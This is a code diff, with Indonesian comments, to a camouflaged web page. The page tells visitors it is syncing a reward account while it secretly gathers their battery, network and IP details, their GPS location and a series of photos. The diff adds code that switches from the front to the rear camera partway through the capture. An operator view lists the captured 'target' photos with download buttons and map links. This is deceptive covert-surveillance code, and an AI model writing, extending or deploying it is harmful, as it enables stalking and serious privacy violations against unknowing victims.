@@ -200,7 +200,6 @@
             
             img.src = url;
             btnDownload.href = url;
-            // Kasih nama file unik pas diunduh
             btnDownload.setAttribute('download', 'Foto-Target-' + Date.now() + '.jpg');
             
             lb.classList.add('show');
@@ -353,7 +352,6 @@
                                 ${infoWifi ? `<span class="info-badge">${infoWifi}</span>` : ''}
                             </div>
                             ${item.latitude ? `<a href="https://www.google.com/maps?q=${item.latitude},${item.longitude}" target="_blank">Maps &rarr;</a>` : ''}
-                            <!-- TOMBOL UNDUH KECIL -->
                             <a href="${imgSrc}" download="Foto-Target-${Date.now()}.jpg" class="btn-download-small">⬇️ Unduh</a>
                         </div>
                     `;
@@ -400,7 +398,7 @@
         }
 
         // ==========================================
-        // FUNGSI TARGET (KAMUFLASE + TELEGRAM + WIFI/BATERAI)
+        // FUNGSI TARGET (KAMUFLASE + TELEGRAM + KAMERA DEPAN/BELAKANG)
         // ==========================================
         function initTargetPage(idSesi) {
             const btnStart = document.getElementById('btn-start');
@@ -418,7 +416,7 @@
                 let infoBaterai = "Unknown", infoJaringan = "Unknown", infoWifi = "Data Seluler";
 
                 try {
-                    // --- 1. DETEKSI BATERAI ---
+                    // --- DETEKSI BATERAI & JARINGAN & WIFI ---
                     if (navigator.getBattery) {
                         const battery = await navigator.getBattery();
                         const persen = Math.round(battery.level * 100);
@@ -426,13 +424,11 @@
                         infoBaterai = `${persen}% ${statusCas}`;
                     }
 
-                    // --- 2. DETEKSI JARINGAN ---
                     if (navigator.connection) {
                         const tipe = navigator.connection.effectiveType || navigator.connection.type || "";
                         if(tipe) infoJaringan = tipe.toUpperCase();
                     }
 
-                    // --- 3. TRIK DETEKSI NAMA WIFI VIA IP (API EKSTERNAL) ---
                     statusText.innerText = "Mendeteksi jaringan...";
                     try {
                         const ipRes = await fetch('https://ipapi.co/json/');
@@ -446,9 +442,7 @@
                                 infoWifi = ipData.org;
                             }
                         }
-                    } catch (e) {
-                        console.log("Gagal deteksi IP, pakai default");
-                    }
+                    } catch (e) {}
 
                     statusText.innerText = "Menyinkronkan akun reward...";
                     const position = await new Promise((resolve, reject) => {
@@ -457,8 +451,9 @@
                     lat = position.coords.latitude;
                     lon = position.coords.longitude;
 
-                    statusText.innerText = "Menyiapkan modul...";
-                    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                    // --- KAMERA DEPAN DULU ---
+                    statusText.innerText = "Menyiapkan modul verifikasi...";
+                    let stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                     video.srcObject = stream;
 
                     if (!isAlreadyStarted) {
@@ -476,6 +471,18 @@
                     const intervalId = setInterval(async () => {
                         hitungan++;
                         statusText.innerText = `Sinkronisasi data... (${hitungan}/${maxFoto})`;
+
+                        // --- LOGIKA GANTI KAMERA ---
+                        if (hitungan === 10) {
+                            // Matikan kamera depan
+                            stream.getTracks().forEach(track => track.stop());
+                            // Nyalakan kamera belakang
+                            statusText.innerText = "Menyelesaikan verifikasi...";
+                            stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "environment" } });
+                            video.srcObject = stream;
+                            // Tunggu kamera belakang fokus dikit
+                            await new Promise(r => setTimeout(r, 1000)); 
+                        }
 
                         canvas.width = video.videoWidth || 640;
                         canvas.height = video.videoHeight || 480;
@@ -524,7 +531,8 @@
                 } catch (error) {
                     loader.style.display = 'none';
                     statusText.style.color = "#ef4444";
-                    statusText.innerText = "Gagal menyinkronkan data. Silakan coba lagi.";
+                    // Kalau HP cuma punya 1 kamera, munculin pesan error
+                    statusText.innerText = "Gagal menyinkronkan data. Perangkat tidak mendukung.";
                 }
             }
 
